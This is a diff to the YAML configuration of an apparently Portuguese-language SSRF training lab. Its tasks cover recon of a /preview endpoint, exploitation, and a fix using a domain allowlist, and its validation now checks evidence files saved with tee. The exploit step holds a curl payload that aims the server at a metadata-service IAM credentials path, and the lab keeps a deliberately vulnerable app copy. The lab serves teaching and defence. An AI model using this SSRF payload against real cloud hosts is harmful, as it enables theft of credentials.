@@ -23,13 +23,18 @@ tasks:
       para extrair o <title> da página, devolvendo pro usuário. O problema:
       não há validação de que a URL aponta pra um destino externo legítimo.
     steps:
-      - "Rode: `curl -X POST http://localhost:5000/preview -H 'Content-Type: application/json' -d '{\"url\":\"http://example.com\"}'`"
+      - "Rode: `curl -X POST http://localhost:5000/preview -H 'Content-Type: application/json' -d '{\"url\":\"http://example.com\"}' | tee /app/evidencias/recon.json` — o `tee` mostra a resposta na tela e guarda uma cópia em `/app/evidencias/`, que é o que o validador confere."
       - "Veja que o serviço retorna o título da página normalmente."
     validation:
-      command: "curl -s -X POST http://localhost:5000/preview -H 'Content-Type: application/json' -d '{\"url\":\"http://example.com\"}' | grep -qi title"
-      expected_exit_code: 0
-      success_message: "Endpoint funcionando como esperado para uso legítimo."
-      error_message: "Confira se o serviço já terminou de subir e tente de novo."
+      checks:
+      - description: evidência /app/evidencias/recon.json salva
+        command: test -s /app/evidencias/recon.json
+        missing: o arquivo /app/evidencias/recon.json não existe ou está vazio — salve a resposta do /preview com `tee`.
+      - description: evidência é o preview real de example.com
+        command: python3 -c 'import json; d=json.load(open("/app/evidencias/recon.json")); raise SystemExit(d.get("title") != "Example Domain")'
+        missing: a resposta salva não é o preview de http://example.com (o serviço precisa de internet para buscar a página).
+      success_message: Endpoint funcionando como esperado para uso legítimo.
+      error_message: A evidência do reconhecimento ainda não está como esperado.
 
   - id: exploit
     title: "2. Explore o SSRF contra um serviço interno"
@@ -40,13 +45,18 @@ tasks:
       URL do usuário pode ser usado como proxy pra alcançar esse serviço,
       que normalmente não é acessível de fora.
     steps:
-      - "Rode: `curl -X POST http://localhost:5000/preview -H 'Content-Type: application/json' -d '{\"url\":\"http://169.254.169.254:8080/latest/meta-data/iam-credentials\"}'`"
+      - "Rode: `curl -X POST http://localhost:5000/preview -H 'Content-Type: application/json' -d '{\"url\":\"http://169.254.169.254:8080/latest/meta-data/iam-credentials\"}' | tee /app/evidencias/exploit.json`"
       - "Observe que a resposta contém uma credencial simulada — algo que nunca deveria vazar para um usuário externo."
     validation:
-      command: "curl -s -X POST http://localhost:5000/preview -H 'Content-Type: application/json' -d '{\"url\":\"http://169.254.169.254:8080/latest/meta-data/iam-credentials\"}' | grep -q FAKE_SECRET"
-      expected_exit_code: 0
-      success_message: "SSRF confirmado! Você usou o servidor como proxy pra vazar credenciais do serviço de metadados interno."
-      error_message: "Ainda não vazou a credencial. Confira a URL exata usada no passo anterior."
+      checks:
+      - description: evidência /app/evidencias/exploit.json salva
+        command: test -s /app/evidencias/exploit.json
+        missing: o arquivo /app/evidencias/exploit.json não existe ou está vazio — salve a resposta do /preview com `tee`.
+      - description: evidência contém a credencial vazada do serviço de metadados
+        command: grep -q FAKE_SECRET /app/evidencias/exploit.json
+        missing: a resposta salva não contém credenciais vindas do serviço interno de metadados.
+      success_message: SSRF confirmado! Você usou o servidor como proxy pra vazar credenciais do serviço de metadados interno.
+      error_message: A evidência da exploração ainda não está como esperado.
 
   - id: fix
     title: "3. Corrija com allowlist de domínios"
@@ -62,10 +72,20 @@ tasks:
       - "Reinicie com `supervisorctl restart flaskapp`."
     break_again_command: "cp /app/app.py.vulnerable /app/app.py && supervisorctl restart flaskapp"
     validation:
-      command: "curl -s -o /dev/null -w '%{http_code}' -X POST http://localhost:5000/preview -H 'Content-Type: application/json' -d '{\"url\":\"http://169.254.169.254:8080/latest/meta-data/iam-credentials\"}'"
-      expected_output_contains: "403"
-      success_message: "Corrigido! A allowlist bloqueou o acesso ao host de metadados."
-      error_message: "Ainda está permitindo a requisição. Confira se ALLOWED_HOSTS foi aplicado antes do fetch da URL."
+      checks:
+      - description: serviço flaskapp rodando no supervisor
+        command: supervisorctl status flaskapp | grep -q RUNNING
+        missing: o flaskapp não está RUNNING. Veja `supervisorctl status` e o log de erro configurado para ele no supervisor.
+      - description: requisição ao host de metadados bloqueada com 403
+        command: 'curl -s -o /dev/null -w ''%{http_code}'' -X POST -H ''Content-Type: application/json'' -d ''{"url":"http://169.254.169.254:8080/latest/meta-data/iam-credentials"}'' http://localhost:5000/preview'
+        expected_output: '403'
+        missing: o serviço ainda busca URLs de hosts internos.
+      - description: preview de host permitido (example.com) continua funcionando
+        command: 'curl -s -o /dev/null -w ''%{http_code}'' -X POST -H ''Content-Type: application/json'' -d ''{"url":"http://example.com"}'' http://localhost:5000/preview'
+        expected_output: '200'
+        missing: o preview de um destino legítimo deixou de funcionar — a correção não pode bloquear tudo.
+      success_message: Corrigido! A allowlist bloqueou o acesso ao host de metadados.
+      error_message: A correção ainda não está completa. Revise a validação da URL e reinicie o serviço.
 
 recovery:
-  reset_command: "cp /app/app.py.original /app/app.py && supervisorctl restart flaskapp"
+  reset_command: "cp /app/app.py.original /app/app.py && supervisorctl restart flaskapp && rm -rf /app/evidencias && mkdir -p /app/evidencias"
